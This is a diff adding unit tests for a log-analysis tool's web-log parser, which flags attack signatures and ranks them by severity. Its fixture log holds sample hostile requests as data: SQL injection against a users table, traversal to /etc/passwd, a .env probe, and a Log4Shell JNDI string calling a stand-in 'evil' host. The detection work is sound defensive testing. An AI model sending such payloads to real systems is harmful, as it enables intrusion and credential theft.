@@ -1090,6 +1090,54 @@ class TestPowerShellDeobf(unittest.TestCase):
         self.assertGreaterEqual(data["ioc_total"], 1)
 
 
+class TestWebLog(unittest.TestCase):
+    LOG = ('185.220.101.4 - - [13/Dec/2026:10:00:01 +0000] "GET /index.html HTTP/1.1" 200 1024 "-" "Mozilla/5.0"\n'
+           '10.0.0.9 - - [13/Dec/2026:10:00:02 +0000] "GET /app?id=1 UNION SELECT u,p FROM users HTTP/1.1" 200 55 "-" "sqlmap/1.7"\n'
+           '45.1.2.3 - - [13/Dec/2026:10:00:03 +0000] "GET /../../etc/passwd HTTP/1.1" 404 0 "-" "curl/8.0"\n'
+           '45.1.2.3 - - [13/Dec/2026:10:00:04 +0000] "GET /.env HTTP/1.1" 404 0 "-" "python-requests/2.31"\n'
+           '1.2.3.4 - - [13/Dec/2026:10:00:06 +0000] "GET /x?q=${jndi:ldap://evil/a} HTTP/1.1" 500 0 "-" "Mozilla"\n'
+           'garbage line that does not parse')
+
+    def test_parse_counts(self):
+        d = dork.parse_web_log(self.LOG)
+        self.assertEqual(d["parsed"], 5)
+        self.assertEqual(d["unparsed"], 1)
+        self.assertEqual(d["status_classes"], {"2xx": 2, "3xx": 0, "4xx": 2, "5xx": 1, "other": 0})
+
+    def test_attack_signatures(self):
+        types = {f["type"]: f for f in dork.parse_web_log(self.LOG)["findings"]}
+        self.assertIn("SQL injection", types)
+        self.assertIn("Path traversal / LFI", types)
+        self.assertIn("Log4Shell / JNDI", types)
+        self.assertIn("Sensitive file probe", types)
+        self.assertIn("Scanner / tool user-agent", types)
+        self.assertEqual(types["SQL injection"]["level"], "high")
+        self.assertEqual(types["SQL injection"]["ips"][0]["value"], "10.0.0.9")
+
+    def test_top_ips(self):
+        d = dork.parse_web_log(self.LOG)
+        self.assertEqual(d["top_ips"][0]["value"], "45.1.2.3")
+        self.assertEqual(d["top_ips"][0]["count"], 2)
+
+    def test_findings_sorted_by_severity(self):
+        levels = [f["level"] for f in dork.parse_web_log(self.LOG)["findings"]]
+        order = {"high": 0, "medium": 1, "low": 2}
+        self.assertEqual(levels, sorted(levels, key=lambda l: order[l]))
+
+    def test_empty_and_clean(self):
+        self.assertEqual(dork.parse_web_log("")["parsed"], 0)
+        clean = '1.1.1.1 - - [13/Dec/2026:10:00:01 +0000] "GET /home HTTP/1.1" 200 10 "-" "Mozilla/5.0"'
+        self.assertEqual(dork.parse_web_log(clean)["findings"], [])
+
+    def test_route(self):
+        import json as _json, urllib.parse
+        st, ct, body, _ = dork.web_route("/api/weblog?text=" + urllib.parse.quote(self.LOG))
+        self.assertEqual(st, 200)
+        data = _json.loads(body)
+        self.assertEqual(data["parsed"], 5)
+        self.assertTrue(any(f["type"] == "SQL injection" for f in data["findings"]))
+
+
 class TestHuntQueries(unittest.TestCase):
     def test_kind_detection(self):
         cases = {"5d41402abc4b2a76b9719d911017c592": "md5",
